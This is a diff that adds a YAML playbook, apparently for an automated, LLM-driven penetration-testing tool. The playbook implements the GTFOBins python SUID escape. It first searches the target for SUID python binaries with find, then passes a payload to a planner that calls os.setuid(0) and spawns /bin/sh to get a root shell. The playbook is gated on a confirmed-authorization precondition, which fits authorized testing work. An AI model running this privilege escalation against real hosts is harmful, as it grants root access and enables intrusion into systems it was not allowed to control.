@@ -1,0 +1,30 @@
+id: gtfobins-python
+match:
+  goal_type: [post, exploit]
+  asset_type: [service, host]
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "GTFOBins python SUID escape on authorized {host}. Read-only discovery of SUID python binary."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        find / -xdev -perm -4000 -type f 2>/dev/null | grep -E '(^|/)python[0-9.]*$' | head -10
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: 'python SUID escape: python -c ''import os; os.setuid(0); os.system("/bin/sh")'''
+      inverse: 'shell-only, no persistent changes'
+      objective: 'Authorize python SUID escape on {host}. Shell only, no file changes.'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 3
+entry: code-exec
+produces: [foothold]
+reversible: true
+preconditions: [target-authorization-confirmed, os-linux]
